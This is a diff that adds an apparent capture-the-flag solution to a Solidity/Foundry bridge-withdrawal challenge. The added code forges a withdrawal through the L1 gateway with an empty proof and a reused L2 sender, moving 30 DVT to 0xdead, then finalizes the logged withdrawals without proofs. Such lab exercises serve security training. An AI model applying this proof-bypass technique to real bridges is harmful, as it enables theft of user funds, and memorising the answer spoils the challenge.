@@ -88,8 +88,56 @@ contract WithdrawalChallenge is Test {
     /**
      * CODE YOUR SOLUTION HERE
      */
+    struct WdData {
+        uint256 nonce;
+        address l2Sender;
+        address target;
+        uint256 ts;
+        bytes message;
+    }
+
     function test_withdrawal() public checkSolvedByPlayer {
-        
+        vm.warp(block.timestamp + 8 days);
+        _forgeWithdrawal();
+        _finalizeJsonWithdrawals();
+    }
+
+    // Operator: sin proof y l2Sender arbitrario. Saca 30 DVT del bridge hacia 0xdead (no al player).
+    function _forgeWithdrawal() private {
+        string memory json = vm.readFile(string.concat(vm.projectRoot(), "/test/withdrawal/withdrawals.json"));
+        WdData memory w0 = _readWd(json, 0);
+        bytes memory m0 = w0.message;
+        bytes memory args = new bytes(m0.length - 4);
+        for (uint256 j = 0; j < args.length; j++) {
+            args[j] = m0[j + 4];
+        }
+        // forwardMessage(nonce, l2Sender, target, message): reusar el l2Sender real del JSON
+        (, address l2SenderIn,,) = abi.decode(args, (uint256, address, address, bytes));
+        bytes memory inner = abi.encodeWithSignature("executeTokenWithdrawal(address,uint256)", address(0xdead), 30e18);
+        bytes memory fwd = abi.encodeWithSignature(
+            "forwardMessage(uint256,address,address,bytes)", uint256(1337), l2SenderIn, address(l1TokenBridge), inner
+        );
+        l1Gateway.finalizeWithdrawal(1337, address(l2Handler), address(l1Forwarder), 0, fwd, new bytes32[](0));
+    }
+
+    function _finalizeJsonWithdrawals() private {
+        string memory json = vm.readFile(string.concat(vm.projectRoot(), "/test/withdrawal/withdrawals.json"));
+        for (uint256 i = 0; i < WITHDRAWALS_AMOUNT; i++) {
+            WdData memory w = _readWd(json, i);
+            l1Gateway.finalizeWithdrawal(w.nonce, w.l2Sender, w.target, w.ts, w.message, new bytes32[](0));
+        }
+    }
+
+    function _readWd(string memory json, uint256 i) private pure returns (WdData memory w) {
+        string memory k = vm.toString(i);
+        bytes memory raw = vm.parseJsonBytes(json, string.concat("$[", k, "].data"));
+        bytes32[] memory tp = vm.parseJsonBytes32Array(json, string.concat("$[", k, "].topics"));
+        (, uint256 ts, bytes memory message) = abi.decode(raw, (bytes32, uint256, bytes));
+        w.nonce = uint256(tp[1]);
+        w.l2Sender = address(uint160(uint256(tp[2])));
+        w.target = address(uint160(uint256(tp[3])));
+        w.ts = ts;
+        w.message = message;
     }
 
     /**
